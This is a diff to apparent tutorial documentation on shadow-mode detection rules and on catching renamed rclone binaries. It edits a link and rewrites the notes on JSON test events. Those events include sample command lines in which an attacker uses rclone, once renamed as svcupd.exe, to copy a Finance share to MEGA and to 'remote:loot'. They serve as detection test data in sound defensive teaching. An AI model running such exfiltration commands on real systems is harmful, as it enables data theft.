@@ -60,7 +60,7 @@ The definitions below work well in practice:
 
 Promotion is a pull request that changes one line, and the description of that pull request is where the evidence goes: how many matches the rule produced in shadow mode, how many were true positives, and what was tuned. That record is what an auditor, or a new team member, will want a year later.
 
-You can enforce the boundary between shadow and production in the conversion step instead of relying on people. The production gate on the [rule packs page](/docs/packs#building-your-own-package) refuses rules below `test`. A second pipeline that refuses rules at `test` and above builds the shadow set from the same folder:
+You can enforce the boundary between shadow and production in the conversion step instead of relying on people. The production gate on the [rule packs page](/docs/packs#build-your-own-gate) refuses rules below `test`. A second pipeline that refuses rules at `test` and above builds the shadow set from the same folder:
 
 ```yaml [pipelines/shadow-only.yml]
 name: Shadow only
@@ -145,14 +145,14 @@ level: high
 ```
 ```json events
 [
-  {"_expect": true, "_note": "rclone by name", "Image": "C:\\Users\\Public\\rclone.exe", "CommandLine": "rclone.exe copy C:\\Shares\\Finance mega:finance --transfers 8"},
-  {"_expect": true, "_note": "renamed rclone", "Image": "C:\\ProgramData\\svcupd.exe", "CommandLine": "svcupd.exe copy \\\\FS01\\Finance remote:loot --config C:\\ProgramData\\rc.conf --transfers 16 --ignore-existing"},
-  {"_expect": false, "_note": "robocopy", "Image": "C:\\Windows\\System32\\Robocopy.exe", "CommandLine": "robocopy C:\\Data D:\\Backup /MIR /MT:16"},
-  {"_expect": false, "_note": "git config", "Image": "C:\\Program Files\\Git\\cmd\\git.exe", "CommandLine": "git.exe config --global core.autocrlf true"}
+  {"_expect": true, "_note": "An attacker runs rclone to copy the Finance share to MEGA", "Image": "C:\\Users\\Public\\rclone.exe", "CommandLine": "rclone.exe copy C:\\Shares\\Finance mega:finance --transfers 8"},
+  {"_expect": true, "_note": "An attacker runs rclone renamed as svcupd.exe to copy Finance files out", "Image": "C:\\ProgramData\\svcupd.exe", "CommandLine": "svcupd.exe copy \\\\FS01\\Finance remote:loot --config C:\\ProgramData\\rc.conf --transfers 16 --ignore-existing"},
+  {"_expect": false, "_note": "A user mirrors a data folder to a backup drive with robocopy", "Image": "C:\\Windows\\System32\\Robocopy.exe", "CommandLine": "robocopy C:\\Data D:\\Backup /MIR /MT:16"},
+  {"_expect": false, "_note": "A developer sets a global line-ending option in git", "Image": "C:\\Program Files\\Git\\cmd\\git.exe", "CommandLine": "git.exe config --global core.autocrlf true"}
 ]
 ```
 
-The fork has a new `id`, points at the upstream rule with `type: derived`, and starts as `experimental` because it has not yet run on live data. The `selection_rclone_cli` list is trimmed for space. The renamed rclone event still shows in red, even though the new selections clearly describe it.
+The fork has a new `id`, points at the upstream rule with `type: derived`, and starts as `experimental` because it has not yet run on live data. The `selection_rclone_cli` list is trimmed for space. The renamed rclone event is still **Missed**, even though the new selections clearly describe it.
 
 Before reading on, find out why. Look at which selections the condition uses, and fix the rule so the [renamed binary](/docs/deeper/renamed) is caught while `robocopy` and `git` stay quiet.
 
@@ -208,10 +208,10 @@ level: high
 ```
 ```json events
 [
-  {"_expect": true, "_note": "rclone by name", "Image": "C:\\Users\\Public\\rclone.exe", "CommandLine": "rclone.exe copy C:\\Shares\\Finance mega:finance --transfers 8"},
-  {"_expect": true, "_note": "renamed rclone", "Image": "C:\\ProgramData\\svcupd.exe", "CommandLine": "svcupd.exe copy \\\\FS01\\Finance remote:loot --config C:\\ProgramData\\rc.conf --transfers 16 --ignore-existing"},
-  {"_expect": false, "_note": "robocopy", "Image": "C:\\Windows\\System32\\Robocopy.exe", "CommandLine": "robocopy C:\\Data D:\\Backup /MIR /MT:16"},
-  {"_expect": false, "_note": "git config", "Image": "C:\\Program Files\\Git\\cmd\\git.exe", "CommandLine": "git.exe config --global core.autocrlf true"}
+  {"_expect": true, "_note": "An attacker runs rclone to copy the Finance share to MEGA", "Image": "C:\\Users\\Public\\rclone.exe", "CommandLine": "rclone.exe copy C:\\Shares\\Finance mega:finance --transfers 8"},
+  {"_expect": true, "_note": "An attacker runs rclone renamed as svcupd.exe to copy Finance files out", "Image": "C:\\ProgramData\\svcupd.exe", "CommandLine": "svcupd.exe copy \\\\FS01\\Finance remote:loot --config C:\\ProgramData\\rc.conf --transfers 16 --ignore-existing"},
+  {"_expect": false, "_note": "A user mirrors a data folder to a backup drive with robocopy", "Image": "C:\\Windows\\System32\\Robocopy.exe", "CommandLine": "robocopy C:\\Data D:\\Backup /MIR /MT:16"},
+  {"_expect": false, "_note": "A developer sets a global line-ending option in git", "Image": "C:\\Program Files\\Git\\cmd\\git.exe", "CommandLine": "git.exe config --global core.autocrlf true"}
 ]
 ```
 
